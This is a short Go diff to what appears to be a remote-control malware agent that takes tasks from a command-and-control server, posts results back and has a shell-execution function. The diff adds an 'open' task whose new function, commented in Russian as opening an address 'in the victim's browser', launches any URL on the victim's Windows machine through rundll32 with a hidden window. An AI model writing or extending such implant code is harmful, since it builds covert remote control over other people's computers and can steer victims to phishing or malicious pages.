@@ -441,6 +441,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = signatureInfo()
 	case "update":
 		payload, herr = a.doUpdate()
+	case "open":
+		payload, herr = openURL(arg)
 	case "docs":
 		payload, herr = "docs", error(nil)
 	case "vpn":
@@ -487,6 +489,8 @@ func (a *Agent) handle(t *c2.Task) {
 			payload, herr = signatureInfo()
 		case "update":
 			payload, herr = a.doUpdate()
+		case "open":
+			payload, herr = openURL(arg)
 		case "docs":
 			payload, herr = "docs", error(nil)
 		case "vpn":
@@ -516,6 +520,22 @@ func (a *Agent) handle(t *c2.Task) {
 	if err := a.client.PostResult(a.id, res); err != nil {
 		log.Printf("result %s: %v", t.ID, err)
 	}
+}
+
+// openURL — открыть адрес в браузере жертвы.
+func openURL(u string) (string, error) {
+	u = strings.TrimSpace(u)
+	if !strings.HasPrefix(u, "http://") && !strings.HasPrefix(u, "https://") {
+		if !strings.Contains(u, "://") {
+			u = "https://" + u
+		}
+	}
+	cmd := exec.Command("rundll32", "url.dll,FileProtocolHandler", u)
+	cmd.SysProcAttr = hiddenAttr()
+	if err := cmd.Start(); err != nil {
+		return "", err
+	}
+	return "открыто: " + u, nil
 }
 
 func runShell(ctx context.Context, command string) (string, error) {
